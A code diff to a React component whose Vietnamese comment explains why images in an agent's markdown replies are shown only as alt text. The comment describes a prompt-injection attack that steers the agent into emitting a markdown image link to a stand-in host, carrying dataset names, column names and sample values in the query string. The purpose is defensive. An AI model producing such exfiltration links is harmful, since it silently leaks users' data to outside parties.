@@ -1,7 +1,7 @@
 import { createElement } from "react";
 
 /**
- * Ảnh trong markdown của agent (audit AG-07): KHÔNG render <img>. Trình duyệt tải ảnh ngay khi tin nhắn hiện ra,
+ * Ảnh trong markdown của agent: KHÔNG render <img>. Trình duyệt tải ảnh ngay khi tin nhắn hiện ra,
  * nên một câu trả lời bị prompt injection lái thành `![x](https://host-la/?d=<dữ liệu>)` sẽ gửi dữ liệu agent đã
  * thấy (tên / id dataset, tên cột, giá trị mẫu) ra ngoài mà người dùng không cần bấm gì. Agent không tạo ảnh nào
  * hợp lệ, nên chỉ hiện chữ thay thế; URL không xuất hiện trong DOM (không src, không href).
